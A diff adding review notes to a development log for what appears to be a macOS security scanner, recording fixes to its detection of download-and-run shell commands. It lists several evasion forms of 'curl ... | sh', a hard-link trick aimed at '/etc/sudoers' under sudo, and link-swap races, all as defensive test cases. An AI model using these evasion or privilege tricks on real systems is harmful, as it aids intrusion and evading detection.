@@ -160,6 +160,8 @@ Verification for every batch: `python3 -m unittest discover -s tests`, `pyflakes
 | 5 | bugs | 9 | 6 | 6 | 0 | no |
 | 5 | code quality | 8 | 12 | 12 | 0 | no |
 | 5 | code quality | 9 | 16 | 16 | 0 | no |
+| 5 | bugs | 10 | 6 | 6 | 0 | cap reached |
+| 5 | security | 9 | 9 | 8 | 0 | no |
 
 ### Stage 1 details
 
@@ -747,6 +749,21 @@ Code quality #9 (on 39588cb; independent review on a `git archive` copy; demo ou
 - The macutil docstring says what the safe reads and writes protect against, under sudo too.
 - README: what sudo refuses, and that commands starting programs from temp folders are flagged.
 - Tests: the saved-mapping test moved to AiMapping (the sweep 8 note said it had; it had not), `test_plural` sits in a Helpers class, the clean-home test no longer filters out real folders (they are patched away since sweep 8), the ransomware file count is exact, and temporary folders come from `mkdtemp()` without repeating `TMPDIR`. Wording here: the tokenizer note no longer says "scanned once" (quoted spans are read again), and the comment note says what still matches.
+
+Bugs #10, security #9 (on 39588cb; two independent reviews on `git archive` copies; root steps run with `is_root` patched, nothing under real sudo; each new test fails on the old code; demo outputs and a real snapshot's offline result byte-identical; a full offline check of this Mac gives the same 712 CVE findings, 5 malware leads and 24 autostart entries). Bugs reaches its cap of 10 sweeps here.
+- Regression from sweep 9: process arguments and launchd `ProgramArguments` are an argument list joined by spaces, not shell text, and a program picks its own argv[0]. A plist with `Program=/bin/bash` and `ProgramArguments=['#', '-c', 'curl ... | sh']` gave no finding, as did `/usr/bin/env #=1 /bin/sh -c ...`. `suspicious_command(..., shell=False)` treats `#` as an ordinary character; the process and launch item checks use it (bugs, security). Test `test_arguments_are_not_shell_text`.
+- A quoted string across lines hid the next command: in `echo "<newline># " ; curl ... | sh` the second line read as a comment, while the shell closes the quote and runs curl. Newlines inside quoted spans are joined before lines are split (security).
+- `$(true)#; curl ... | sh` (`)` before `#` does not start a comment in the shell), `curl URL${u#|} | sh` (`${...}` is one word), `curl $'http://e/\'x' | sh` (ANSI-C quoting) and `|\` or `|&` at the end of a line followed by a blank or comment line all went unflagged (bugs, security).
+- Still missed: `| s\h`, `| "ba"sh`, `c""url`, `| ${IFS}sh` (words are matched again with quotes, backslashes and `${IFS}` removed), `| DEBUG=1 sh`, `| arch -arm64 bash`, `| caffeinate -i bash`, `| timeout 9 bash`, one or two filters between curl and the shell (`| gunzip | sh`, `| rev | xxd -r -p | sh`), `sh <<< "$(curl ...)"` and `curl -o /tmp/p ...; sh /tmp/p`. All are caught; `curl | gunzip | tar x`, `curl ifconfig.me | rev` and `curl -o /tmp/x.tgz ... && tar xf ...` stay clean, and the padded-input timing test still holds (security).
+- The nohup rule flagged `nohup ollama serve > /tmp/ollama.log 2>&1 &` as High because the log went to /tmp; the temp path must now be what nohup runs, perhaps through a shell or interpreter (bugs).
+- Under sudo a hard link planted as `cvedb.sqlite-shm` (a user can hard-link `/etc/sudoers` into their own folder) made root overwrite the target with SQLite bytes. `user_link` counts a regular file with a second link, so the database files refuse it (security).
+- The reports folder was checked for links once, then the compare with earlier reports (which a user can slow down with large files) ran before the JSON name was reserved; swapping the folder for a link in that time put a root-owned report anywhere. `unused_stamp` and `write_json` check again. A swap between that check and the `open` is still possible in principle; closing it needs every write made relative to one folder descriptor, which is a larger change than the gap justifies here (security).
+- Under sudo a `--out` path through a user link was refused only after the whole check had run, so the results were lost; it is checked first now and again before writing (bugs). In `test_root_does_not_write_through_user_links`.
+- An escape code in an app's version (`3.0.16\x1b[2J`) reached the terminal and the fix script comment; versions go through `strip_invisible` like names (security). Test `test_app_version_escape_codes_are_dropped`.
+- Explain could send secrets from cron lines and launch agent commands: `//user:pw@host` with no scheme, `mongodump -p`, `security add-generic-password -w`, `--oauth2-bearer`, `curl -u :TOKEN`, `--proxy-user`, `curl -E cert:pw`, `STRIPE_KEY=`, `?key=`, `-H "X-Auth: ..."`, `ngrok authtoken`, `zip -P`, `7z -p`, `openssl -k`, `smbclient -U user%pw`, `lftp -u user,pw`, `--pw`, `--pin`, `--credentials`, `pw=`. All are removed now. The other way round, a bare `--key`/`-key`, any `--*-file` option and a value that is a path or the word "option" are kept, so `openssl req -key server.key`, `--key-file /etc/ssl/k.pem` and "--root-password option" read as written (security, bugs).
+- The Firefox channel files had no size limit (a 1 GB sparse file took 2 GB of memory); they are capped at 1 MB (security).
+- Left as is: `os.makedirs` for the data folder runs before the link check, so under sudo a planted link can at worst make an empty root-owned folder (security, low).
+- README: 161 tests.
 
 ## Stage 4: midpoint review
 
